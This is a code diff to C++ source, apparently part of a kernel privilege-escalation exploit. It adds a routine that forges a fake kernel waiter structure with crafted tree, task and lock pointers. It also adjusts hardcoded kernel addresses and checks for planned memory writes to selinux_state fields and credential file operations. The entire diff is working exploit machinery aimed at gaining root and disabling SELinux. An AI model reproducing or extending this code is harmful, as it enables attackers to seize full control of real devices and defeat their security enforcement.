@@ -53,6 +53,30 @@ namespace lsprivilege::memory {
                span_store64(buffer, waiter_offset + lock_offset, fake_lock);
     }
 
+    bool encode_sigreturn_waiter(std::span<std::byte> stamp, uintptr_t tree_pc,
+                                 uintptr_t tree_right, uintptr_t tree_left,
+                                 uintptr_t waiter_task, uintptr_t fake_lock,
+                                 uint32_t task_word_off,
+                                 uint32_t lock_word_off) noexcept {
+        constexpr uint32_t kTreePcWord = 0x00;
+        constexpr uint32_t kTreeRightWord = 0x08;
+        constexpr uint32_t kTreeLeftWord = 0x10;
+        constexpr uint32_t kStampBytes = 0x50;
+        if ((task_word_off & 7U) != 0 || (lock_word_off & 7U) != 0) return false;
+        if (stamp.size() < kStampBytes || task_word_off > stamp.size() - 8U ||
+            lock_word_off > stamp.size() - 8U) {
+            return false;
+        }
+        for (std::size_t i = 0; i < stamp.size(); i++) stamp[i] = std::byte{0};
+        if (!span_store64(stamp, kTreePcWord, tree_pc) ||
+            !span_store64(stamp, kTreeRightWord, tree_right) ||
+            !span_store64(stamp, kTreeLeftWord, tree_left)) {
+            return false;
+        }
+        if (!span_store64(stamp, task_word_off, waiter_task)) return false;
+        return span_store64(stamp, lock_word_off, fake_lock);
+    }
+
     PayloadWriteLayout payload_write_layout(
         const WriteRequest *request, uintptr_t page_base,
         uintptr_t default_fops, uintptr_t credential_fops,
@@ -99,7 +123,7 @@ namespace lsprivilege::memory {
         /* W1 stores its page-derived value across selinux_state fields. An even
      * byte 2 clears `initialized` and breaks every subsequent SID lookup. */
         if (request->mode == WriteMode::Zero && request->preserve_child &&
-            ((layout->right >> 16) & 1) == 0)
+            ((layout->right >> 24) & 0xff) == 0)
             return 0;
         return 1;
     }
@@ -129,14 +153,14 @@ namespace lsprivilege::memory {
             },
             {
                 0xffffff8000124000ULL, WriteMode::Zero, 0,
-                0xffffff8800210100ULL, 0xffffff8000124000ULL
+                0xffffff8801210100ULL, 0xffffff8000124000ULL
             },
             {
                 0xffffff8000125000ULL, WriteMode::Credential, 0,
                 0xffffff802abfd588ULL, 0xffffff8000125000ULL
             },
         };
-        const uintptr_t page = 0xffffff8800210000ULL;
+        const uintptr_t page = 0xffffff8801210000ULL;
         const uintptr_t init_cred = 0xffffff802abfd588ULL;
         for (size_t i = 0; i < std::size(vectors); ++i) {
             std::array<unsigned char, kCompactWaiterBytes> current{};
